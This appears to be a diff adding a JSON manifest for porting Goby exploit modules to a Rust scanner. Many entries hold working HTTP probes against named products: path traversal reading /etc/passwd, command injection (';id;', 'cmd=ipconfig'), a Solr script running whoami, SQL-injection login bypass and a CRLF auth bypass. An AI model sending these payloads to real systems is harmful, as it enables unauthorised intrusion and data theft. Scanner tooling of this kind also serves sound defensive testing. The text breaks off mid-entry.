@@ -1,0 +1,2238 @@
+{
+  "358": {
+    "source": "goby/golib/exploits/user/ACTI_camera_images_File_read.go",
+    "sha256": "d463c8fc5a1de5adeddf9b3167b73659e835d697965fd8754cf57329162f8eee",
+    "name": "ACTI Camera images File read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File",
+      "runtime parameterized request construction/output formatting"
+    ],
+    "scan_callback_sha256": "e775aa6de5aa21f33b031585310ee2e1c0f85d3ec6e4fc3b028942a8d2a23bb5",
+    "exploit_callback_sha256": "7013c35ddfeb223db72810320c54c768ebb9338c3d0e6d73d9494525fe67587b",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/images/../../../../../../../../etc/passwd",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "364": {
+    "source": "goby/golib/exploits/user/AceNet_AceReporter_Report_component_Arbitrary_file_download.go",
+    "sha256": "890bc33aa27dc4cb84050578bb35671f3500a51c0362b539c80d724de7598ee3",
+    "name": "AceNet AceReporter Report component Arbitrary file download",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "438": {
+    "source": "goby/golib/exploits/user/Atlassian_Confluence_Webwork_OGNL_Inject_CVE_2022_26134.go",
+    "sha256": "59515d8671b1efd48a83aa3caa0be649816e34ee0675e6301899ddcbc72cd3b5",
+    "name": "Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "518": {
+    "source": "goby/golib/exploits/user/D_Link_Dir_645_getcfg.php_Account_password_disclosure_CVE_2019_17506.go",
+    "sha256": "cbf284c86503c63de128d6db8f22aeeccd91ca71055475eaca6688d65ac2a1eb",
+    "name": "D-Link Dir-645 getcfg.php Account password disclosure (CVE-2019-17506)",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "original callback performs HTTP exploit actions outside typed DSL; exact source operation list recorded"
+    ],
+    "scan_callback_sha256": "c61477797074874e51bf52b10f778bec87ee143eacf1ecf0637245d42f1ab5db",
+    "exploit_callback_sha256": "39d925109fad702c18dd2b910ddb1e7cf0446b58e882ab6a1e5086a7d62b63cf",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/getcfg.php",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "SERVICES=DEVICE.ACCOUNT&attack=ture%0D%0AAUTHORIZED_GROUP%3D1",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "password"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "535": {
+    "source": "goby/golib/exploits/user/D_Link_ShareCenter_DNS_320_system_mgr.cgi_RCE.go",
+    "sha256": "dae02d5eaa11a0fb789332074b4a2f76daa9579234388fbe5b8ca4369184dfbc",
+    "name": "D-Link ShareCenter DNS-320 system_mgr.cgi RCE",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: Cmd",
+      "regex response extraction with Go capture/index/replacement behavior",
+      "parameter insertion and command output extraction require a staged callback adapter"
+    ],
+    "scan_callback_sha256": "1de34adb3e5c54c4d763156823eaab2e138cd9615688666174e9dd7ac77b0baa",
+    "exploit_callback_sha256": "74e45e9a4e6e50a61e9e0280722e06322d2a8955a2358bc57e2220b7c255c09c",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/cgi-bin/system_mgr.cgi?cmd=cgi_get_log_item&total=;id;",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "uid"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "567": {
+    "source": "goby/golib/exploits/user/ESAFENET_DLP_dataimport_RCE.go",
+    "sha256": "4713bc503677c0854b7ef6be59d039f74c00897e8db0755fad91248a94e1a4f6",
+    "name": "ESAFENET DLP dataimport RCE",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: Cmd",
+      "regex response extraction with Go capture/index/replacement behavior"
+    ],
+    "scan_callback_sha256": "6616b5dc9adcae0cb6757b1a89c123927032db8ba2a97c2d253f0eec63bb0dd0",
+    "exploit_callback_sha256": "1c39b2317b36eae02485b1cda5f6f5147d00515fb5d18c04c5eac46c21f9cffb",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/solr/flow/dataimport?command=full-import&verbose=false&clean=false&commit=false&debug=true&core=tika&name=dataimport&dataConfig=%0A%3CdataConfig%3E%0A%3CdataSource%20name%3D%22streamsrc%22%20type%3D%22ContentStreamDataSource%22%20loggerLevel%3D%22TRACE%22%20%2F%3E%0A%0A%20%20%3Cscript%3E%3C!%5BCDATA%5B%0A%20%20%20%20%20%20%20%20%20%20function%20poc(row)%7B%0A%20var%20bufReader%20%3D%20new%20java.io.BufferedReader(new%20java.io.InputStreamReader(java.lang.Runtime.getRuntime().exec(%22whoami%22).getInputStream()))%3B%0A%0Avar%20result%20%3D%20%5B%5D%3B%0A%0Awhile(true)%20%7B%0Avar%20oneline%20%3D%20bufReader.readLine()%3B%0Aresult.push(%20oneline%20)%3B%0Aif(!oneline)%20break%3B%0A%7D%0A%0Arow.put(%22title%22%2Cresult.join(%22%5Cn%5Cr%22))%3B%0Areturn%20row%3B%0A%0A%7D%0A%0A%5D%5D%3E%3C%2Fscript%3E%0A%0A%3Cdocument%3E%0A%20%20%20%20%3Centity%0A%20%20%20%20%20%20%20%20stream%3D%22true%22%0A%20%20%20%20%20%20%20%20name%3D%22entity1%22%0A%20%20%20%20%20%20%20%20datasource%3D%22streamsrc1%22%0A%20%20%20%20%20%20%20%20processor%3D%22XPathEntityProcessor%22%0A%20%20%20%20%20%20%20%20rootEntity%3D%22true%22%0A%20%20%20%20%20%20%20%20forEach%3D%22%2FRDF%2Fitem%22%0A%20%20%20%20%20%20%20%20transformer%3D%22script%3Apoc%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cfield%20column%3D%22title%22%20xpath%3D%22%2FRDF%2Fitem%2Ftitle%22%20%2F%3E%0A%20%20%20%20%3C%2Fentity%3E%0A%3C%2Fdocument%3E%0A%3C%2FdataConfig%3E%0A%20%20%20%20%0A%20%20%20%20%20%20%20%20%20%20%20",
+          "header": {
+            "Content-type": "multipart/form-data; boundary=1966379a3af80fe4102863061a103a3e"
+          },
+          "data": "--1966379a3af80fe4102863061a103a3e\r\nContent-Disposition: form-data; name=\"stream.body\"; filename=\"stream.body\"\r\n\r\n<?xml version=\"1.0\" encoding=\"UTF-8\"?><RDF><item/></RDF>\r\n--1966379a3af80fe4102863061a103a3e--",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "system"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "573": {
+    "source": "goby/golib/exploits/user/Elasticsearch_Remote_Code_Execution_CVE_2014_3120.go",
+    "sha256": "a3d232e6dffb6f13595031b1db9c9a2f1e33688c4b1e18f52a2ce769c07bd788",
+    "name": "Elasticsearch Remote Code Execution CVE-2014-3120",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "572": {
+    "source": "goby/golib/exploits/user/Elasticsearch_Remote_Code_Execution_CVE_2015_1427.go",
+    "sha256": "b97ba9c5c2424320b274e7cf537e0c84c18b73de1f6bf361204c051a7d0fc7a1",
+    "name": "Elasticsearch Remote Code Execution CVE-2015-1427",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "582": {
+    "source": "goby/golib/exploits/user/F5_BIG_IP_login_bypass_CVE_2022_1388.go",
+    "sha256": "b81d1b32b1592e5369a7db9a60a53053418fbae63f30c199a29fb18b53359036",
+    "name": "F5-BIG-IP-login-bypass-CVE-2022-1388",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "587": {
+    "source": "goby/golib/exploits/user/FLIR_AX8_Arbitrary_File_Download_Vulnerability_CNVD-2021-39018.go",
+    "sha256": "41d087e95491d973016b4a6df79f544943a962fcd695b5bdc003ae717e286521",
+    "name": "FLIR-AX8 Arbitrary File Download Vulnerability",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "600": {
+    "source": "goby/golib/exploits/user/ForgeRock_AM_RCE_CVE_2021_35464.go",
+    "sha256": "129c1d518cb4a17270fa960bf480967dc39d64f6c0028c82d1f1c91599819bd3",
+    "name": "ForgeRock AM RCE CVE-2021-35464",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "628": {
+    "source": "goby/golib/exploits/user/H3C_HG659_lib_File_read.go",
+    "sha256": "2eaa37be60ff7ea8b70c6e3922d86b75e70786d45cb2eca2fa0b6351509f2d11",
+    "name": "H3C HG659 lib File Read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File",
+      "parameter insertion and command output extraction require a staged callback adapter"
+    ],
+    "scan_callback_sha256": "1e0ba0b794ad5cb84613df47386c23070789127b336d844c0cba2d0d7a4c8636",
+    "exploit_callback_sha256": "b4c24dab40304ea636c736ccf7f098e5b30d7d0fbea3af9007764d3106a88d24",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/lib///....//....//....//....//....//....//....//....//etc//passwd",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root:"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "630": {
+    "source": "goby/golib/exploits/user/H3C_IMC_dynamiccontent.properties.xhtm_RCE.go",
+    "sha256": "2848e4c0a63377e04adb62c411e6402ecfc4e5a4e47b9b2dd50c70a87c65f424",
+    "name": "H3C IMC dynamiccontent.properties.xhtm RCE",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: Cmd"
+    ],
+    "scan_callback_sha256": "e6594f5a1b5dad49bfb73466a78a6ddf2c89915916881823cc895e3d3ab9e4dd",
+    "exploit_callback_sha256": "4487cfc1e156b294a91d591cfe5783ec1ef87f06b43da7897e7b44113abaa4ff",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/imc/javax.faces.resource/dynamiccontent.properties.xhtml",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "pfdrt=sc&ln=primefaces&pfdrid=uMKljPgnOTVxmOB%2BH6%2FQEPW9ghJMGL3PRdkfmbiiPkUDzOAoSQnmBt4dYyjvjGhVqupdmBV%2FKAe9gtw54DSQCl72JjEAsHTRvxAuJC%2B%2FIFzB8dhqyGafOLqDOqc4QwUqLOJ5KuwGRarsPnIcJJwQQ7fEGzDwgaD0Njf%2FcNrT5NsETV8ToCfDLgkzjKVoz1ghGlbYnrjgqWarDvBnuv%2BEo5hxA5sgRQcWsFs1aN0zI9h8ecWvxGVmreIAuWduuetMakDq7ccNwStDSn2W6c%2BGvDYH7pKUiyBaGv9gshhhVGunrKvtJmJf04rVOy%2BZLezLj6vK%2BpVFyKR7s8xN5Ol1tz%2FG0VTJWYtaIwJ8rcWJLtVeLnXMlEcKBqd4yAtVfQNLA5AYtNBHneYyGZKAGivVYteZzG1IiJBtuZjHlE3kaH2N2XDLcOJKfyM%2FcwqYIl9PUvfC2Xh63Wh4yCFKJZGA2W0bnzXs8jdjMQoiKZnZiqRyDqkr5PwWqW16%2FI7eog15OBl4Kco%2FVjHHu8Mzg5DOvNevzs7hejq6rdj4T4AEDVrPMQS0HaIH%2BN7wC8zMZWsCJkXkY8GDcnOjhiwhQEL0l68qrO%2BEb%2F60MLarNPqOIBhF3RWB25h3q3vyESuWGkcTjJLlYOxHVJh3VhCou7OICpx3NcTTdwaRLlw7sMIUbF%2FciVuZGssKeVT%2FgR3nyoGuEg3WdOdM5tLfIthl1ruwVeQ7FoUcFU6RhZd0TO88HRsYXfaaRyC5HiSzRNn2DpnyzBIaZ8GDmz8AtbXt57uuUPRgyhdbZjIJx%2FqFUj%2BDikXHLvbUMrMlNAqSFJpqoy%2FQywVdBmlVdx%2BvJelZEK%2BBwNF9J4p%2F1fQ8wJZL2LB9SnqxAKr5kdCs0H%2FvouGHAXJZ%2BJzx5gcCw5h6%2Fp3ZkZMnMhkPMGWYIhFyWSSQwm6zmSZh1vRKfGRYd36aiRKgf3AynLVfTvxqPzqFh8BJUZ5Mh3V9R6D%2FukinKlX99zSUlQaueU22fj2jCgzvbpYwBUpD6a6tEoModbqMSIr0r7kYpE3tWAaF0ww4INtv2zUoQCRKo5BqCZFyaXrLnj7oA6RGm7ziH6xlFrOxtRd%2BLylDFB3dcYIgZtZoaSMAV3pyNoOzHy%2B1UtHe1nL97jJUCjUEbIOUPn70hyab29iHYAf3%2B9h0aurkyJVR28jIQlF4nT0nZqpixP%2Fnc0zrGppyu8dFzMqSqhRJgIkRrETErXPQ9sl%2BzoSf6CNta5ssizanfqqCmbwcvJkAlnPCP5OJhVes7lKCMlGH%2BOwPjT2xMuT6zaTMu3UMXeTd7U8yImpSbwTLhqcbaygXt8hhGSn5Qr7UQymKkAZGNKHGBbHeBIrEdjnVphcw9L2BjmaE%2BlsjMhGqFH6XWP5GD8FeHFtuY8bz08F4Wjt5wAeUZQOI4rSTpzgssoS1vbjJGzFukA07ahU%3D&cmd=ipconfig",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "Windows"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "635": {
+    "source": "goby/golib/exploits/user/H3C_Next_generation_firewall_File_read.go",
+    "sha256": "0317ff21f6f217f49ddc5b758722f8de2dc5b1e90e53f09e4a52063fb104480e",
+    "name": "H3C Next generation firewall File read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File"
+    ],
+    "scan_callback_sha256": "7e9b2282135e8878a8658f7c1ed7db24dc8ff680d9a217004deab1bfe8e0a715",
+    "exploit_callback_sha256": "6de20718be250bf45564138e4ed08aa0d715bc0a2b240acc90bc47dc9ce53bf1",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/webui/?g=sys_dia_data_down&file_name=../../../../../etc/passwd",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "633": {
+    "source": "goby/golib/exploits/user/H3C_SecPath_Operation_Login_bypass.go",
+    "sha256": "a759442582c3a7864d9a618d72323aa8502f36ca8ec0c58da68636f6dd6b7472",
+    "name": "H3C SecPath Operation Login bypass",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "source_callback_noop_returns_input_result"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "original exploit callback returns input ExploitResult without success or a request; no successful exploit behavior exists to port"
+    ],
+    "scan_callback_sha256": "a01ee3c95288a0f2843e4b439066839b9be534df8974382f42d8b5003fca63b8",
+    "exploit_callback_sha256": "fa3d7d587f9098ca2ccfd7b150075d64daecfdd153ccc200e4d50befef8e4edd",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/audit/gui_detail_view.php?token=1&id=%5C&uid=%2Cchr(97))%20or%201:%20print%20chr(121)%2bchr(101)%2bchr(115)%0d%0a%23&login=admin",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "审计管理员"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "642": {
+    "source": "goby/golib/exploits/user/HEJIA_PEMS_SystemLog.cgi_Arbitrary_file_download.go",
+    "sha256": "98a70df57aa7a6015a603bb4b69adf1e8f7df1b56787c78d90b702a02b8fcf46",
+    "name": "HEJIA PEMS SystemLog.cgi Arbitrary file_download",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File",
+      "runtime parameterized request construction/output formatting"
+    ],
+    "scan_callback_sha256": "becb518bb0f390106ebcd01ca6cb7ca9abf6e9312b1d2901f780135c47120b8b",
+    "exploit_callback_sha256": "00d4363932d0f1f4dda719178bd44f22895b1cdd1955e7756b85234c10d25479",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/cgi-bin/SystemLog.cgi?loadLogContent",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "Filename=/etc/passwd",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "649": {
+    "source": "goby/golib/exploits/user/HanWang_Time_Attendance_SQL_injection.go",
+    "sha256": "bff52ef17723f85de939988239021d4ca6d88beda5e1b46e08ec032d967273bf",
+    "name": "HanWang Time Attendance SQL injection",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "source_callback_noop_returns_input_result"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "original exploit callback returns input ExploitResult without success or a request; no successful exploit behavior exists to port"
+    ],
+    "scan_callback_sha256": "9744088acb7139b3701950f361d264fb4a8d96f096d12b7d1ac1be0ccbfc3553",
+    "exploit_callback_sha256": "fa3d7d587f9098ca2ccfd7b150075d64daecfdd153ccc200e4d50befef8e4edd",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/Login/Check",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "strName=admin' or 1=1--&strPwd=admin",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "ok"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "656": {
+    "source": "goby/golib/exploits/user/Holographic_AI_network_operation_and_maintenance_platform_RCE.go",
+    "sha256": "3011790cfcf0f01401ce23db4addd00402fcefe8eb31b5fe4141991101fce245",
+    "name": "Holographic AI network operation and maintenance platform RCE",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "661": {
+    "source": "goby/golib/exploits/user/Huijietong_cloud_video_fileDownload_File_read.go",
+    "sha256": "0e7f8c470f473ed9e4b3b6c94dcbd208f78e7fd5153bbcccedbe9319bd341e42",
+    "name": "Huijietong cloud video fileDownload File read",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File",
+      "runtime parameterized request construction/output formatting"
+    ],
+    "scan_callback_sha256": "e85c34d504e3e19453f3af5fae3aff9e9e1df185d9de509f91f0b196b27284be",
+    "exploit_callback_sha256": "c2a69b00206729d90c9cc0c4ed6e22339e23a715d924d72e590a7685c2eac94a",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "POST",
+          "uri": "/fileDownload?action=downloadBackupFile",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "fullPath=/etc/passwd",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "root"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "660": {
+    "source": "goby/golib/exploits/user/Huijietong_cloud_video_list_Information_leakage.go",
+    "sha256": "1cfcc503ad6d82257cb6c07772ea409df0b6752c4e119a4d27a88eb6c0bf0344",
+    "name": "Huijietong cloud video list Information leakage",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "source_callback_noop_returns_input_result"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "original exploit callback returns input ExploitResult without success or a request; no successful exploit behavior exists to port"
+    ],
+    "scan_callback_sha256": "ea9f07e34fc6dbd9596d3663a07d1539aa1fb5eb6d547d759031d1d98a1820ce",
+    "exploit_callback_sha256": "b2a6e6252bba3b58f0fefd2a940ccc2d52512e9488faf733441d2646a71f0b16",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/him/api/rest/V1.0/system/log/list?filePath=../",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
+          "operation": "AND",
+          "checks": [
+            {
+              "type": "item",
+              "variable": "$code",
+              "operation": "==",
+              "value": "200"
+            },
+            {
+              "type": "item",
+              "variable": "$body",
+              "operation": "contains",
+              "value": "absolutePath"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "674": {
+    "source": "goby/golib/exploits/user/JEEWMS_Arbitrary_File_Read_Vulnerability.go",
+    "sha256": "957d8125be93b871659e96cbdedc92ca616844c07277f1896a8208bfa4a81437",
+    "name": "JEEWMS Arbitrary File Read Vulnerability",
+    "phases": {
+      "scan": "dsl_registration_no_native_scan_override",
+      "exploit": "dsl_registration_no_native_exploit_override"
+    },
+    "native_scan_required": false,
+    "native_exploit_required": false,
+    "scan_problems": [],
+    "exploit_problems": [],
+    "scan_callback_sha256": null,
+    "exploit_callback_sha256": null,
+    "validation": "source-only translation; original callback never executed"
+  },
+  "677": {
+    "source": "goby/golib/exploits/user/Jellyfin_Audio_File_read_CVE_2021_21402.go",
+    "sha256": "168242ac070842fba592c90859f1fc2dd6bec8d67ccd4032c6ddd831d8508bb4",
+    "name": "Jellyfin Audio File read (CVE-2021-21402)",
+    "phases": {
+      "scan": "fixed_http_callback_translated_to_typed_rust_generator_input",
+      "exploit": "native_exploit_callback_not_translated"
+    },
+    "native_scan_required": true,
+    "native_exploit_required": true,
+    "scan_problems": [],
+    "exploit_problems": [
+      "dynamic exploit parameters: File",
+      "parameter insertion and command output extraction require a staged callback adapter",
+      "Go query escaping of runtime exploit parameter"
+    ],
+    "scan_callback_sha256": "98bbd47a1060ccedcf3ab672b9d52ce52d7074a0d7402d3239fc1ad990a0c8c5",
+    "exploit_callback_sha256": "5cb09e3b8cfeaf0f0afdb7adc9b89aa551d5b35a6e4ff64f875722d841d62160",
+    "validation": "source-only translation; original callback never executed",
+    "scan_steps": [
+      "AND",
+      {
+        "Request": {
+          "method": "GET",
+          "uri": "/Audio/1/hls/..%5C..%5C..%5C..%5C..%5C..%5CWindows%5Cwin.ini/stream.mp3/",
+          "header": {
+            "Content-type": "application/x-www-form-urlencoded"
+          },
+          "data": "",
+          "data_type": "text",
+          "follow_redirect": false
+        },
+        "ResponseTest": {
+          "type": "group",
